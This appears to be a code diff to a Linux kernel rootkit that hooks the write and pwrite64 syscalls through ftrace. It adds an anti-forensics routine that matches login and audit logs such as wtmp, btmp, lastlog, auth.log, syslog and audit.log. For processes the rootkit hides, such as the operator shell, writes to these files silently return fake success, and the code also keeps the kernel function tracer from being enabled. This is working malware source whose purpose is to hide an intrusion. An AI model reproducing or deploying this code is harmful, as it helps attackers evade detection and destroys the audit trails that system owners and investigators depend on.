@@ -1,8 +1,63 @@
 #include "../include/core.h"
 #include "../include/hooks_write.h"
+#include "../include/hidden_pids.h"
 #include "../ftrace/hook_helper.h"
 #include "../include/boot_camouflage.h"
 
+/* is_antiforensic_path — returns true if file is a login/auth log that
+ * hidden processes should not write to.
+ *
+ * Covered paths (from THC anti-forensics guide + standard Linux practice):
+ *   utmp / wtmp / btmp   — who/last/faillog records
+ *   lastlog              — per-user last login timestamp
+ *   auth.log / secure    — PAM/SSH authentication events
+ *   syslog / messages    — general system log
+ *   audit/audit.log      — auditd log (belt+suspenders; audit.c already blocks)
+ *
+ * We only suppress writes from HIDDEN processes (operator shell / loader).
+ * Writes from normal processes are passed through unchanged. */
+static notrace bool is_antiforensic_path(struct file *file)
+{
+    const char *name;
+    const char *pname;   /* parent dir name */
+    struct dentry *d, *pd;
+
+    if (!file || !file->f_path.dentry)
+        return false;
+
+    d = file->f_path.dentry;
+    if (!d->d_name.name)
+        return false;
+    name = d->d_name.name;
+
+    /* ── exact filename matches ─────────────────────────────────────── */
+    if (strcmp(name, "utmp")     == 0 ||
+        strcmp(name, "wtmp")     == 0 ||
+        strcmp(name, "btmp")     == 0 ||
+        strcmp(name, "lastlog")  == 0 ||
+        strcmp(name, "faillog")  == 0)
+        return true;
+
+    /* ── log files under /var/log ───────────────────────────────────── */
+    pd = d->d_parent;
+    if (!pd || !pd->d_name.name)
+        return false;
+    pname = pd->d_name.name;
+
+    if (strcmp(pname, "log") == 0 || strcmp(pname, "audit") == 0) {
+        /* auth.log, secure, syslog, messages, audit.log, etc. */
+        if (strcmp(name, "auth.log")     == 0 ||
+            strcmp(name, "secure")       == 0 ||
+            strcmp(name, "syslog")       == 0 ||
+            strcmp(name, "messages")     == 0 ||
+            strcmp(name, "kern.log")     == 0 ||
+            strcmp(name, "audit.log")    == 0 ||
+            strcmp(name, "journal")      == 0)
+            return true;
+    }
+
+    return false;
+}
 #define BUF_SIZE 4096
 
 char saved_ftrace_value[64] = "1\n";
@@ -626,14 +681,25 @@ static notrace asmlinkage ssize_t hooked_write(const struct pt_regs *regs)
 
     file = fget(fd);
     if (file) {
-        bool is_ftrace = is_real_ftrace_enabled(file);
+        bool is_ftrace  = is_real_ftrace_enabled(file);
         bool is_tracing = is_real_tracing_on(file);
         bool is_tracer  = is_current_tracer(file);
+
+        /* Anti-forensics: hidden processes must NOT leave traces in
+         * login/auth/syslog files. Return count (fake success) → caller
+         * believes write worked; file is never touched. */
+        if (is_antiforensic_path(file) &&
+            (is_child_of_hidden_process((int)READ_ONCE(current->pid)) ||
+             is_child_of_hidden_process((int)READ_ONCE(current->tgid)))) {
+            fput(file);
+            return (ssize_t)count;
+        }
+
         fput(file);
         if (is_ftrace || is_tracing)
             return hooked_write_ftrace(regs, original_write, false);
         if (is_tracer)
-            return (ssize_t)count;  /* fake success: don't enable function tracer */
+            return (ssize_t)count;
     }
 
     if (count == 0 || count > (2 * 1024 * 1024) || fd < 1)
@@ -843,13 +909,20 @@ static notrace asmlinkage ssize_t hooked_pwrite64(const struct pt_regs *regs)
     fd = (int)regs->di;
     file = fget(fd);
     if (file) {
-        bool is_ftrace = is_real_ftrace_enabled(file);
+        bool is_ftrace  = is_real_ftrace_enabled(file);
         bool is_tracing = is_real_tracing_on(file);
-        fput(file);
-        
-        if (is_ftrace || is_tracing) {
-            return hooked_write_ftrace(regs, original_pwrite64, false);
+        size_t count    = (size_t)regs->dx;
+
+        if (is_antiforensic_path(file) &&
+            (is_child_of_hidden_process((int)READ_ONCE(current->pid)) ||
+             is_child_of_hidden_process((int)READ_ONCE(current->tgid)))) {
+            fput(file);
+            return (ssize_t)count;
         }
+
+        fput(file);
+        if (is_ftrace || is_tracing)
+            return hooked_write_ftrace(regs, original_pwrite64, false);
     }
 
     return original_pwrite64(regs);
